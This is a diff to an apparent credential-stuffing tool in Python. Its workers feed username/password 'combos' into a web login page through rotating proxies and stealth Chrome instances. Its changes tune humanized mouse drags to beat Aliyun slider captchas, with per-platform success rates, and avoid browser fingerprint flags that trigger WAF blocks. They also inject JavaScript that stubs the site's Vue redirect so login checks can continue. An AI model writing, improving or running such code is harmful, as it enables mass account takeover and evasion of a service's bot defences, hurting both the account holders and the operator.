@@ -430,7 +430,14 @@ def _kill_pid_tree(pid: int | None):
         return
     try:
         if os.name == 'nt':
-            subprocess.run(["taskkill", "/F", "/T", "/PID", str(pid)], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=5)
+            subprocess.run(
+                ["taskkill", "/F", "/T", "/PID", str(pid)],
+                stdin=subprocess.DEVNULL,
+                stdout=subprocess.DEVNULL,
+                stderr=subprocess.DEVNULL,
+                creationflags=getattr(subprocess, 'CREATE_NO_WINDOW', 0),
+                timeout=3.0,
+            )
         else:
             descs = _proc_descendants(pid)
             try:
@@ -481,7 +488,7 @@ def _terminate_cdp_proc_entry(entry: tuple | None):
     if proc is not None and proc.poll() is None:
         with contextlib.suppress(Exception):
             proc.terminate()
-            proc.wait(timeout=1.5)
+            proc.wait(timeout=0.8)
         if proc.poll() is None:
             with contextlib.suppress(Exception):
                 proc.kill()
@@ -497,6 +504,22 @@ def _cleanup_cdp_proc(pid: int | None):
     _terminate_cdp_proc_entry(entry)
     _stop_xvfb_entry(xv_entry)
 
+async def _run_daemon_blocking(fn, *args, timeout_s: float = 2.5):
+    """Run blocking cleanup on a daemon thread so asyncio.run() never hangs on default executor shutdown."""
+    loop = asyncio.get_running_loop()
+    fut = loop.create_future()
+    def _worker():
+        try:
+            res = fn(*args)
+            if not loop.is_closed():
+                loop.call_soon_threadsafe(lambda f=fut, r=res: f.done() or f.set_result(r))
+        except BaseException as exc:
+            if not loop.is_closed():
+                loop.call_soon_threadsafe(lambda f=fut, e=exc: f.done() or f.set_exception(e))
+    t = threading.Thread(target=_worker, daemon=True)
+    t.start()
+    return await asyncio.wait_for(fut, timeout=timeout_s)
+
 async def _close_cdp_browser(b_obj) -> None:
     """Close a clean-Chrome CDP handle, its Chromium process tree, temp profile, and Playwright driver."""
     global _driver_pid, _pw_instance
@@ -506,28 +529,36 @@ async def _close_cdp_browser(b_obj) -> None:
     # Send Browser.close so Chrome flushes Cache_Data/index cleanly before PID cleanup
     try:
         if hasattr(b_obj, 'new_browser_cdp_session'):
-            cdp_bs = await asyncio.wait_for(b_obj.new_browser_cdp_session(), timeout=1.5)
-            await asyncio.wait_for(cdp_bs.send("Browser.close"), timeout=1.5)
+            cdp_bs = await asyncio.wait_for(b_obj.new_browser_cdp_session(), timeout=1.0)
+            await asyncio.wait_for(cdp_bs.send("Browser.close"), timeout=1.0)
     except Exception:
         pass
     with contextlib.suppress(BaseException):
-        await asyncio.wait_for(b_obj.close(), timeout=3.0)
+        await asyncio.wait_for(b_obj.close(), timeout=1.5)
+    _clean_coros = []
     if meta_pid:
         entry = _CDP_PROCS.pop(meta_pid, None)
         xv_entry = _CDP_XVFBS.pop(meta_pid, None)
-        await asyncio.to_thread(_terminate_cdp_proc_entry, entry)
-        await asyncio.to_thread(_kill_pid_tree, meta_pid)
+        def _proc_clean():
+            _terminate_cdp_proc_entry(entry)
+            _kill_pid_tree(meta_pid)
+        _clean_coros.append(_run_daemon_blocking(_proc_clean, timeout_s=2.5))
         _stop_xvfb_entry(xv_entry)
         _driver_pids.discard(meta_pid)
         if _driver_pid == meta_pid:
             _driver_pid = None
     if meta_pw is not None:
-        with contextlib.suppress(BaseException):
-            await asyncio.wait_for(meta_pw.stop(), timeout=2.5)
+        async def _stop_pw():
+            with contextlib.suppress(BaseException):
+                await asyncio.wait_for(meta_pw.stop(), timeout=1.5)
+        _clean_coros.append(_stop_pw())
         if meta_pw in _pw_instances:
             _pw_instances.remove(meta_pw)
         if _pw_instance is meta_pw:
             _pw_instance = None
+    if _clean_coros:
+        with contextlib.suppress(BaseException):
+            await asyncio.gather(*_clean_coros, return_exceptions=True)
 
 def _is_cdp_non_incognito_browser(b_obj) -> bool:
     return bool(_USING_PATCHRIGHT and not _PLAT['is_termux_native'] and b_obj is not None and b_obj in _BROWSER_META)
@@ -602,6 +633,55 @@ def _save_http_cache_seed(src_dir: str, seed_dir: str | None = None, ttl_s: floa
             return False
 
 
+def _is_http_cache_seed_fresh(seed_dir: str | None = None, ttl_s: float = _HTTP_CACHE_SEED_TTL_S) -> bool:
+    """Return True when the node-wide HTTP cache seed directory exists, is non-empty, and is within TTL."""
+    src = seed_dir or _HTTP_CACHE_SEED_DIR
+    if not src or not os.path.isdir(src):
+        return False
+    try:
+        if not any(os.scandir(src)):
+            return False
+        return (time.time() - os.path.getmtime(src)) < float(ttl_s)
+    except OSError:
+        return False
+
+async def _prewarm_http_cache_seed(px_conf: dict | None = None, timeout_s: float = 12.0) -> bool:
+    """Pre-warm the shared HTTP disk cache seed once before multi-worker fanout so initial workers hit disk cache."""
+    if _is_http_cache_seed_fresh():
+        return True
+    warm_dir = tempfile.mkdtemp(prefix=f"obv_seedwarm_{os.getpid()}_")
+    warm_b = None
+    bridge_ref = None
+    try:
+        px_srv = ''
+        if PROXY_ENABLED and px_conf:
+            px_srv, bridge_ref = await _open_cdp_proxy_bridge(px_conf)
+        warm_b = await asyncio.wait_for(
+            launch_browser_smart(headless=HEADLESS, humanize=True, proxy_server=px_srv, disk_cache_dir=warm_dir),
+            timeout=timeout_s,
+        )
+        if warm_b and getattr(warm_b, 'contexts', None):
+            w_ctx = warm_b.contexts[0]
+            w_page = w_ctx.pages[0] if w_ctx.pages else await asyncio.wait_for(w_ctx.new_page(), timeout=6.0)
+            await _apply_cdp_asset_blocks(w_page, w_ctx)
+            await w_page.goto(LOGIN_PAGE, wait_until="domcontentloaded", timeout=int(timeout_s * 1000))
+            with contextlib.suppress(Exception):
+                await w_page.wait_for_load_state("networkidle", timeout=3500)
+        await _close_cdp_browser(warm_b)
+        warm_b = None
+        return await _run_daemon_blocking(_save_http_cache_seed, warm_dir, timeout_s=4.0)
+    except Exception:
+        return False
+    finally:
+        if warm_b is not None:
+            with contextlib.suppress(BaseException):
+                await _close_cdp_browser(warm_b)
+        if bridge_ref is not None:
+            with contextlib.suppress(Exception):
+                _pb_obj, _pb_port, _pb_slot = bridge_ref
+                _pb_obj.close_zero_auth_port(_pb_port, remove_slot_user=_pb_slot)
+        shutil.rmtree(warm_dir, ignore_errors=True)
+
 def _prune_stale_cache_dirs(max_age_s: float = 21600.0) -> int:
     """Delete orphaned obv_cache_* temp dirs older than max_age_s left by killed runs."""
     tmp_root = tempfile.gettempdir()
@@ -634,9 +714,45 @@ def _kill_driver_tree():
         pids.add(_driver_pid)
     _driver_pid = None
     _driver_pids.clear()
-    for pid in pids:
-        _cleanup_cdp_proc(pid)
-        _kill_pid_tree(pid)
+    if os.name == 'nt' and pids:
+        ud_dirs = []
+        for pid in pids:
+            entry = _CDP_PROCS.pop(pid, None)
+            xv_entry = _CDP_XVFBS.pop(pid, None)
+            if entry:
+                proc, ud_dir = entry
+                if proc is not None and proc.poll() is None:
+                    with contextlib.suppress(Exception):
+                        proc.terminate()
+                if ud_dir:
+                    ud_dirs.append(ud_dir)
+            _stop_xvfb_entry(xv_entry)
+        tk_procs = []
+        for pid in pids:
+            if not pid:
+                continue
+            with contextlib.suppress(Exception):
+                tk_procs.append(subprocess.Popen(
+                    ["taskkill", "/F", "/T", "/PID", str(pid)],
+                    stdin=subprocess.DEVNULL,
+                    stdout=subprocess.DEVNULL,
+                    stderr=subprocess.DEVNULL,
+                    creationflags=getattr(subprocess, 'CREATE_NO_WINDOW', 0),
+                ))
+        dl_tk = time.monotonic() + 1.5
+        for tp in tk_procs:
+            rem = max(0.05, dl_tk - time.monotonic())
+            with contextlib.suppress(Exception):
+                tp.wait(timeout=rem)
+            if tp.poll() is None:
+                with contextlib.suppress(Exception):
+                    tp.kill()
+        for ud_dir in ud_dirs:
+            shutil.rmtree(ud_dir, ignore_errors=True)
+    else:
+        for pid in pids:
+            _cleanup_cdp_proc(pid)
+            _kill_pid_tree(pid)
     xp_list = list(_XVFB_PROCS)
     _XVFB_PROCS.clear()
     if _XVFB_PROC is not None and _XVFB_PROC not in xp_list:
@@ -2806,7 +2922,7 @@ async def _human_drag(page, ctx, sx, sy, dist, fast: bool = True):
         if not use_touch:
             R = lambda a, b: a + random.random() * (b - a)
             if _USING_PATCHRIGHT or _USING_STEALTH_PATCH:
-                # Replicate CloakBrowser humanize curve: off-knob Bezier approach + smooth single-arc ballistic drag
+                # Off-knob Bezier approach + platform-tuned drag: S-curve+overshoot on WinGUI (94%+), ballistic arc on Linux SwiftShader (80-92%).
                 ax0 = max(10.0, sx + R(-140.0, 160.0))
                 ay0 = max(10.0, sy + R(-240.0, -80.0))
                 app_steps = random.randint(8, 10)
@@ -2814,26 +2930,52 @@ async def _human_drag(page, ctx, sx, sy, dist, fast: bool = True):
                 cy_off = R(-22.0, 22.0)
                 tx_end = sx + R(-1.2, 1.2)
                 ty_end = sy + R(-1.2, 1.2)
+                is_win_plat = bool(_PLAT.get('is_win'))
                 for i in range(app_steps + 1):
                     t = i / app_steps
                     mt = 1.0 - t
                     px = mt * mt * ax0 + 2 * mt * t * ((ax0 + tx_end) / 2 + cx_off) + t * t * tx_end
                     py = mt * mt * ay0 + 2 * mt * t * ((ay0 + ty_end) / 2 + cy_off) + t * t * ty_end
                     await page.mouse.move(px, py)
-                    await asyncio.sleep(R(0.006, 0.012))
-                await asyncio.sleep(R(0.012, 0.024))
+                    await asyncio.sleep(R(0.005, 0.010) if is_win_plat else R(0.006, 0.012))
+                await asyncio.sleep(R(0.010, 0.020) if is_win_plat else R(0.012, 0.024))
                 await page.mouse.down()
-                await asyncio.sleep(R(0.020, 0.036))
-                dsteps = random.randint(9, 11)
-                arc_amp = R(-5.0, 5.0)
-                span_x = (sx + dist) - tx_end
-                for i in range(1, dsteps + 1):
-                    t = i / dsteps
-                    e = 1.0 - (1.0 - t) ** 2.4
-                    dy = math.sin(t * math.pi) * arc_amp + (R(-0.25, 0.25) if i < dsteps else 0.0)
-                    await page.mouse.move(tx_end + span_x * e, ty_end + dy)
-                    await asyncio.sleep(R(0.008, 0.015))
-                await asyncio.sleep(R(0.008, 0.018))
+                await asyncio.sleep(R(0.018, 0.030) if is_win_plat else R(0.020, 0.036))
+                target_x = sx + dist
+                if is_win_plat:
+                    overshoot = R(1.0, 3.0) if dist >= 40 else 0.0
+                    peak_x = target_x + overshoot
+                    dsteps = random.randint(11, 14)
+                    arc_amp = R(-4.5, 4.5)
+                    span_x = peak_x - tx_end
+                    drag_budget = R(0.16, 0.23)
+                    step_base = drag_budget / dsteps
+                    for i in range(1, dsteps + 1):
+                        t = i / dsteps
+                        e = t * t * t * (10.0 - 15.0 * t + 6.0 * t * t)
+                        dy = math.sin(t * math.pi) * arc_amp + (R(-0.25, 0.25) if i < dsteps else 0.0)
+                        await page.mouse.move(tx_end + span_x * e, ty_end + dy)
+                        wt = step_base * (1.25 if (i <= 2 or i >= dsteps - 1) else 0.85) * R(0.8, 1.2)
+                        await asyncio.sleep(wt)
+                    if overshoot > 0.0:
+                        await asyncio.sleep(R(0.012, 0.022))
+                        await page.mouse.move(target_x + overshoot * R(0.35, 0.55), ty_end + R(-0.3, 0.3))
+                        await asyncio.sleep(R(0.014, 0.024))
+                        await page.mouse.move(target_x, ty_end + R(-0.2, 0.2))
+                    else:
+                        await page.mouse.move(target_x, ty_end + R(-0.2, 0.2))
+                    await asyncio.sleep(R(0.010, 0.018))
+                else:
+                    dsteps = random.randint(9, 11)
+                    arc_amp = R(-5.0, 5.0)
+                    span_x = target_x - tx_end
+                    for i in range(1, dsteps + 1):
+                        t = i / dsteps
+                        e = 1.0 - (1.0 - t) ** 2.4
+                        dy = math.sin(t * math.pi) * arc_amp + (R(-0.25, 0.25) if i < dsteps else 0.0)
+                        await page.mouse.move(tx_end + span_x * e, ty_end + dy)
+                        await asyncio.sleep(R(0.008, 0.015))
+                    await asyncio.sleep(R(0.008, 0.018))
                 await page.mouse.up()
                 return True
             if fast and not _USING_STEALTH_PATCH:
@@ -3043,9 +3185,9 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
                 return 1.04
             return 1.04 if cur_m < 1.0 else 0.96
 
-        if _USING_PATCHRIGHT:
-            # Aliyun Captcha needs a brief beat after DOM mount for pointer/sensor init (plus ~0.22s drag approach before mousedown).
-            await asyncio.sleep(0.18)
+        if _USING_PATCHRIGHT and not getattr(page, '_obv_warmed', False):
+            # Brief sensor init beat only on cold DOM mount (drag approach adds ~75ms before mousedown).
+            await asyncio.sleep(0.08 if _PLAT.get('is_win') else 0.18)
         mult = 1.0
         for _try_idx in range(3):
             if _try_idx > 0:
@@ -3078,7 +3220,7 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
                                 break
                         if refreshed_box:
                             if _USING_PATCHRIGHT:
-                                await asyncio.sleep(0.18)
+                                await asyncio.sleep(0.08 if _PLAT.get('is_win') else 0.18)
                             box = refreshed_box
                         elif cur_box:
                             box = cur_box
@@ -3184,8 +3326,6 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
                     still = True
                     mult = _next_mult(mult)
                     break
-                if t001_seen:
-                    await asyncio.sleep(0.08)
             if (not still) or t001_seen:
                 stats['waf_solved'] += 1
                 if not _TUI_ACTIVE:
@@ -4675,8 +4815,9 @@ async def _launch_browser_smart_locked(headless=True, humanize=True, proxy_serve
         _xvfb_owned = None
         _disp_lbl = 'WinGUI'
         if _PLAT['is_win']:
+            pr_args.append('--force-device-scale-factor=1')
             if headless:
-                pr_args.append('--window-position=-32000,-32000')
+                pr_args.extend(['--window-position=32,32', '--window-size=960,720'])
             eff_headless = False
         else:
             disp = _ensure_xvfb_display(force_new=True)
@@ -4699,7 +4840,10 @@ async def _launch_browser_smart_locked(headless=True, humanize=True, proxy_serve
                 cdp_port = _alloc_free_port()
                 cdp_dir = tempfile.mkdtemp(prefix='obv_cdp_')
                 cmd_pr = [chrome_bin, f'--remote-debugging-port={cdp_port}', f'--user-data-dir={cdp_dir}', *pr_args]
-                cdp_proc = subprocess.Popen(cmd_pr, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, env=launch_env)
+                _popen_kw = {'stdin': subprocess.DEVNULL, 'stdout': subprocess.DEVNULL, 'stderr': subprocess.DEVNULL, 'env': launch_env}
+                if os.name == 'nt':
+                    _popen_kw['creationflags'] = getattr(subprocess, 'CREATE_NEW_PROCESS_GROUP', 0x00000200)
+                cdp_proc = subprocess.Popen(cmd_pr, **_popen_kw)
                 pr_pid = cdp_proc.pid
                 if pr_pid:
                     _driver_pid = pr_pid
@@ -4719,7 +4863,7 @@ async def _launch_browser_smart_locked(headless=True, humanize=True, proxy_serve
                         def _probe_cdp():
                             with opener_no_proxy.open(f"{cdp_url}/json/version", timeout=0.4) as r:
                                 return r.status == 200
-                        if await asyncio.to_thread(_probe_cdp):
+                        if await _run_daemon_blocking(_probe_cdp, timeout_s=1.0):
                             cdp_ready = True
                             break
                     except Exception:
@@ -4729,6 +4873,8 @@ async def _launch_browser_smart_locked(headless=True, humanize=True, proxy_serve
                     raise RuntimeError("Chrome CDP endpoint timeout")
                 pw_pr = await _pr_async_playwright().start()
                 _pw_instance = pw_pr
+                if pw_pr not in _pw_instances:
+                    _pw_instances.append(pw_pr)
                 b = await asyncio.wait_for(
                     pw_pr.chromium.connect_over_cdp(cdp_url),
                     timeout=15.0,
@@ -4737,17 +4883,16 @@ async def _launch_browser_smart_locked(headless=True, humanize=True, proxy_serve
                 _USING_PATCHRIGHT = True
                 # Keep native Chrome platform/UA/WebGL unspoofed (Win32 spoof triggers Aliyun F001).
                 _USING_PATCHRIGHT_LINUX = False
-                _pw_instances.append(pw_pr)
                 _BROWSER_META[b] = (pr_pid, pw_pr)
                 if not _TUI_ACTIVE:
                     p_out(f"{c(GREEN)}[*] Patchright Chrome CDP ({_disp_lbl}) [{_PLAT['tag']}] ready ✓{W}")
                 return b
             except BaseException as pr_err:
-                if isinstance(pr_err, (asyncio.CancelledError, KeyboardInterrupt, SystemExit)):
-                    raise
                 if pw_pr is not None:
                     with contextlib.suppress(BaseException):
-                        await asyncio.wait_for(pw_pr.stop(), timeout=3.0)
+                        await asyncio.wait_for(asyncio.shield(pw_pr.stop()), timeout=1.0)
+                    if pw_pr in _pw_instances:
+                        _pw_instances.remove(pw_pr)
                 if pr_pid:
                     _cleanup_cdp_proc(pr_pid)
                     _kill_pid_tree(pr_pid)
@@ -4759,6 +4904,8 @@ async def _launch_browser_smart_locked(headless=True, humanize=True, proxy_serve
                 if _driver_pid == pr_pid:
                     _driver_pid = None
                 _pw_instance = None
+                if isinstance(pr_err, (asyncio.CancelledError, KeyboardInterrupt, SystemExit)):
+                    raise
                 dbg(f"Patchright Chrome launch failed ({pr_err}) → falling back")
 
     lic_key = _ACTIVE_LICENSE_KEY or activate_cloak_license()
@@ -5249,17 +5396,43 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                 email_input = await page.query_selector('input[type="text"], input[type="email"]') or inputs[0]
                 pwd_input = await page.query_selector('input[type="password"]') or inputs[1]
                 if _USING_PATCHRIGHT:
+                    _STUB_VUE_JUMP_JS = """() => {
+                        let el = document.querySelector('.content-but');
+                        while (el) {
+                            if (el.__vue__ && el.__vue__.submit) {
+                                el.__vue__.jump = function() {};
+                                if (el.__vue__.$router) el.__vue__.$router.push = function() {};
+                                return true;
+                            }
+                            el = el.parentElement;
+                        }
+                        return !!(document.querySelector('input[type="password"]') && document.querySelector('.content-but')?.__vue__);
+                    }"""
+                    _VUE_MOUNTED_JS = """() => {
+                        if (!document.querySelector('input[type="password"]')) return false;
+                        let el = document.querySelector('.content-but');
+                        while (el) {
+                            if (el.__vue__ && el.__vue__.submit) return true;
+                            el = el.parentElement;
+                        }
+                        return !!(document.querySelector('.content-but')?.__vue__);
+                    }"""
                     async def _pr_fill_and_submit():
                         nonlocal email_input, pwd_input, _skip_initial_submit
                         if (not getattr(page, '_obv_warmed', False)) and hasattr(page, 'wait_for_load_state'):
                             _vue_ready = False
                             with contextlib.suppress(Exception):
-                                _vue_ready = bool(await page.evaluate("() => !!(document.querySelector('input[type=\"password\"]') && document.querySelector('.content-but')?.__vue__)"))
+                                _vue_ready = bool(await page.evaluate(_VUE_MOUNTED_JS))
                             if not _vue_ready:
                                 with contextlib.suppress(Exception):
                                     await page.wait_for_load_state('load', timeout=2500)
                                 with contextlib.suppress(Exception):
-                                    await page.wait_for_load_state('networkidle', timeout=700)
+                                    _vue_ready = bool(await page.evaluate(_VUE_MOUNTED_JS))
+                                if not _vue_ready:
+                                    with contextlib.suppress(Exception):
+                                        await page.wait_for_load_state('networkidle', timeout=700)
+                        with contextlib.suppress(Exception):
+                            await page.evaluate(_STUB_VUE_JUMP_JS)
                         _flk = fill_lock if fill_lock is not None else (_get_win_fill_lock() if _PLAT.get('is_win') else contextlib.nullcontext())
                         async with _flk:
                             for _ftry in range(3):
@@ -5357,27 +5530,30 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                     else: await page.keyboard.press('Enter')
 
         async def _wait_req_or_early_slider(max_s: float = 1.5) -> str:
-            if req_sent.is_set() or resp_event.is_set():
-                return ''
-            try:
-                await asyncio.wait_for(req_sent.wait(), timeout=min(0.18, max_s))
-                return ''
-            except asyncio.TimeoutError:
-                pass
-            if req_sent.is_set() or resp_event.is_set():
-                return ''
-            try:
-                _st_q = await page.evaluate(_SLIDER_STATE_JS)
-                if _st_q and _st_q.get('vis'):
-                    return 'SLIDER'
-                if await page.evaluate(_client_err_js, [user, passw]):
-                    return 'CLIENT_ERR'
-            except Exception:
-                pass
-            if max_s > 0.18 and not resp_event.is_set():
-                with contextlib.suppress(asyncio.TimeoutError):
-                    await asyncio.wait_for(req_sent.wait(), timeout=max_s - 0.18)
-            return ''
+            dl = time.monotonic() + max(0.0, max_s)
+            while True:
+                if req_sent.is_set() or resp_event.is_set():
+                    return ''
+                rem = dl - time.monotonic()
+                if rem <= 0:
+                    return ''
+                try:
+                    await asyncio.wait_for(req_sent.wait(), timeout=min(0.14, rem))
+                    return ''
+                except asyncio.TimeoutError:
+                    pass
+                if req_sent.is_set() or resp_event.is_set():
+                    return ''
+                try:
+                    _st_q = await page.evaluate(_SLIDER_STATE_JS)
+                    if _st_q and _st_q.get('vis'):
+                        return 'SLIDER'
+                    if await page.evaluate(_client_err_js, [user, passw]):
+                        return 'CLIENT_ERR'
+                except Exception:
+                    pass
+                if time.monotonic() >= dl:
+                    return ''
 
         # 3. Fast client-validation + early slider check (avoid 1.5s blind sleep if slider/client-err popped before POST)
         _early_wait_tag = ''
@@ -5482,7 +5658,7 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                     return _proxy_err_res()
                 if api_result["json"] or api_result["had_waf"]:
                     break
-                await _wait_req_or_resp(req_sent, resp_event, timeout_s=(1.8 if api_result["waf_html"] else 0.8))
+                await _wait_req_or_resp(req_sent, resp_event, timeout_s=(1.8 if api_result["waf_html"] else (1.2 if _METER_PROXY is not None else 0.8)))
                 if api_result["proxy_407"] and not api_result["json"]:
                     return 'ERR', {'message': '407_TRAFFIC_EXHAUSTED', 'proxy_407': True}
                 if api_result["proxy_err"] and not api_result["had_waf"] and not api_result["json"]:
@@ -5508,6 +5684,8 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                                 let el = document.querySelector('.content-but');
                                 while (el) {
                                     if (el.__vue__ && el.__vue__.submit) {
+                                        el.__vue__.jump = function() {};
+                                        if (el.__vue__.$router) el.__vue__.$router.push = function() {};
                                         el.__vue__.submitState = false;
                                         el.__vue__.submitforbiden = false;
                                         break;
@@ -6962,13 +7140,8 @@ async def _get_proxy_bridge() -> _LocalMeteringProxy:
         await _PROXY_BRIDGE.start()
     return _PROXY_BRIDGE
 
-async def _open_cdp_proxy_bridge(px_conf: dict) -> tuple[str, tuple[_LocalMeteringProxy, int, str]]:
-    """Return ('http://127.0.0.1:<port>', cleanup_ref) so non-incognito Chrome --proxy-server needs no auth prompt."""
-    if _is_metered_slot_url(px_conf) and _METER_PROXY is not None:
-        su = px_conf.get('username') or ''
-        if su in _METER_PROXY._slots:
-            bp = await _METER_PROXY.open_zero_auth_port(su)
-            return f"http://127.0.0.1:{bp}", (_METER_PROXY, bp, '')
+def _build_raw_proxy_url(px_conf: dict) -> str:
+    """Format a normalized proxy config dict into a full scheme://[user:pass@]host[:port] URL."""
     srv = px_conf.get('server') or ''
     sp = urllib.parse.urlsplit(srv)
     sch = sp.scheme or 'http'
@@ -6978,7 +7151,42 @@ async def _open_cdp_proxy_bridge(px_conf: dict) -> tuple[str, tuple[_LocalMeteri
     u = px_conf.get('username') or ''
     p = px_conf.get('password') or ''
     cred = f"{urllib.parse.quote(u, safe='')}:{urllib.parse.quote(p, safe='')}@" if (u or p) else ''
-    raw_up = f"{sch}://{cred}{h_fmt}{port_s}"
+    return f"{sch}://{cred}{h_fmt}{port_s}"
+
+_CDP_BLOCKED_ASSET_URLS = (
+    '*.woff2', '*.woff2?*',
+    '*.woff', '*.woff?*',
+    '*.ttf', '*.ttf?*',
+    '*.eot', '*.eot?*',
+    '*.map', '*.map?*',
+)
+
+async def _apply_cdp_asset_blocks(page, ctx, enabled: bool | None = None) -> bool:
+    """Block non-essential webfont/sourcemap URLs via CDP Network.setBlockedURLs (no Fetch interception)."""
+    if enabled is None:
+        enabled = os.environ.get('UFASPROXY_CDP_BLOCK_FONTS', '0').strip().lower() in ('1', 'true', 'yes', 'on')
+    if not enabled or ctx is None or not hasattr(ctx, 'new_cdp_session'):
+        return False
+    try:
+        cdp_s = getattr(page, '_net_cdp', None) or getattr(page, '_doc_cdp', None)
+        if cdp_s is None:
+            cdp_s = await ctx.new_cdp_session(page)
+            page._doc_cdp = cdp_s
+        if getattr(page, '_net_cdp', None) is None:
+            await cdp_s.send("Network.enable")
+        await cdp_s.send("Network.setBlockedURLs", {"urls": list(_CDP_BLOCKED_ASSET_URLS)})
+        return True
+    except Exception:
+        return False
+
+async def _open_cdp_proxy_bridge(px_conf: dict) -> tuple[str, tuple[_LocalMeteringProxy, int, str]]:
+    """Return ('http://127.0.0.1:<port>', cleanup_ref) so non-incognito Chrome --proxy-server needs no auth prompt."""
+    if _is_metered_slot_url(px_conf) and _METER_PROXY is not None:
+        su = px_conf.get('username') or ''
+        if su in _METER_PROXY._slots:
+            bp = await _METER_PROXY.open_zero_auth_port(su)
+            return f"http://127.0.0.1:{bp}", (_METER_PROXY, bp, '')
+    raw_up = _build_raw_proxy_url(px_conf)
     pb = await _get_proxy_bridge()
     loc_u = pb.register_slot(raw_up)
     loc_p = parse_proxy(loc_u) or {}
@@ -7248,12 +7456,14 @@ def _next_err_recheck_count(err_map: dict[str, tuple[str, str]], done_set: set[s
     return cand_n
 
 
-def _needs_browser_drag_lock(shared_browser: bool, n_tabs: int) -> tuple[bool, bool]:
-    """Return (use_mouse_lock, bring_front): CDP touch & headless CloakBrowser isolate input per page."""
+def _needs_browser_drag_lock(shared_browser: bool, n_tabs: int, cdp_per_worker: bool = False) -> tuple[bool, bool]:
+    """Return (use_mouse_lock, bring_front): isolated cdp_per_worker 1-tab browsers never need bring_front."""
     if _PLAT.get('is_termux_native') or (_PLAT.get('is_android') and not _USING_PATCHRIGHT):
         return False, False
     if HEADLESS and not _USING_STEALTH_PATCH:
         return False, False
+    if cdp_per_worker and int(n_tabs) <= 1:
+        return True, False
     return True, bool(shared_browser or n_tabs > 1)
 
 
@@ -7353,7 +7563,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                     pass
                 # Snapshot only after Chrome exits cleanly so Windows Cache_Data locks are released.
                 if worker_cache_dir and (slider_cleared or stats.get('checked', 0) > 0):
-                    await asyncio.to_thread(_save_http_cache_seed, worker_cache_dir)
+                    await _run_daemon_blocking(_save_http_cache_seed, worker_cache_dir, timeout_s=4.0)
             if owned_bridge_ref is not None:
                 try:
                     _pb_obj, _pb_port, _pb_slot = owned_bridge_ref
@@ -7379,6 +7589,46 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 browser_state['active'] = max(0, browser_state['active'] - 1)
                 if browser_state['active'] == 0:
                     browser_state['zero_evt'].set()
+
+    def _can_hotswap_cdp(force_respawn: bool = False) -> bool:
+        if (not _use_cdp_def) or force_respawn:
+            return False
+        if browser_state is not None and browser_state.get('force_recycle'):
+            return False
+        if owned_cdp_b is None or ctx is None or pages[0] is None:
+            return False
+        try:
+            if hasattr(owned_cdp_b, 'is_connected') and not owned_cdp_b.is_connected():
+                return False
+            if hasattr(pages[0], 'is_closed') and pages[0].is_closed():
+                return False
+        except Exception:
+            return False
+        if PROXY_ENABLED and owned_bridge_ref is None:
+            return False
+        return True
+
+    async def _goto_login_and_prep(p) -> None:
+        _nav_ms = 25000 if _METER_PROXY is not None else 15000
+        p.set_default_timeout(_nav_ms)
+        with contextlib.suppress(Exception):
+            p._obv_warmed = False
+        goto_resp = await p.goto(LOGIN_PAGE, wait_until="domcontentloaded", timeout=_nav_ms)
+        # Inject overscroll CSS post-navigation so Windows Patchright skips add_init_script (which disables HTTP disk cache!).
+        with contextlib.suppress(Exception):
+            await p.evaluate(
+                "() => { if (document.getElementById('__cb_ob_css')) return; "
+                "const tgt = document.head || document.documentElement; if (!tgt) return; "
+                "const s = document.createElement('style'); s.id = '__cb_ob_css'; "
+                "s.textContent = 'html, body { overscroll-behavior-x: none !important; overscroll-behavior: none !important; }'; "
+                "tgt.appendChild(s); }"
+            )
+        if not TRACK_BYTES and _METER_PROXY is None and goto_resp is not None:
+            try:
+                _cl_g = goto_resp.headers.get('content-length')
+                stats['bytes_used'] += (int(_cl_g) + 450) if (_cl_g and str(_cl_g).isdigit()) else 12000
+            except Exception:
+                pass
 
     async def _attach_page(p):
         if TRACK_BYTES and _METER_PROXY is None:
@@ -7425,31 +7675,14 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 await cdp_doc.send("Page.addScriptToEvaluateOnNewDocument", {"source": _doc_src})
             except Exception:
                 pass
+        if _USING_PATCHRIGHT:
+            await _apply_cdp_asset_blocks(p, ctx)
         if (not _USING_PATCHRIGHT) and not getattr(ctx, '_route_installed', False):
             await p.route("**/*" if _METER_PROXY is not None else _ROUTE_RE, _route_filter)
-        _nav_ms = 25000 if _METER_PROXY is not None else 15000
-        p.set_default_timeout(_nav_ms)
-        with contextlib.suppress(Exception):
-            p._obv_warmed = False
-        goto_resp = await p.goto(LOGIN_PAGE, wait_until="domcontentloaded", timeout=_nav_ms)
-        # Inject overscroll CSS post-navigation so Windows Patchright skips add_init_script (which disables HTTP disk cache!).
-        with contextlib.suppress(Exception):
-            await p.evaluate(
-                "() => { if (document.getElementById('__cb_ob_css')) return; "
-                "const tgt = document.head || document.documentElement; if (!tgt) return; "
-                "const s = document.createElement('style'); s.id = '__cb_ob_css'; "
-                "s.textContent = 'html, body { overscroll-behavior-x: none !important; overscroll-behavior: none !important; }'; "
-                "tgt.appendChild(s); }"
-            )
-        if not TRACK_BYTES and _METER_PROXY is None and goto_resp is not None:
-            try:
-                _cl_g = goto_resp.headers.get('content-length')
-                stats['bytes_used'] += (int(_cl_g) + 450) if (_cl_g and str(_cl_g).isdigit()) else 12000
-            except Exception:
-                pass
+        await _goto_login_and_prep(p)
 
-    async def open_context_and_page(max_attempts: int = 0, rotate_ip: bool = False) -> bool:
-        """Open a new context on sticky proxy + navigate to login page."""
+    async def open_context_and_page(max_attempts: int = 0, rotate_ip: bool = False, force_respawn: bool = False) -> bool:
+        """Open a new context (or hot-swap proxy in-place on living Chrome CDP) + navigate to login page."""
         nonlocal worker_epoch, ctx_vpn_epoch, ctx, owned_cdp_b, owned_bridge_ref, rot_user_info, cur_proxy_info, pool_idx, slider_cleared, ctx_counted, cur_browser, held_proxy_srv, _last_ctx_err
         if max_attempts <= 0:
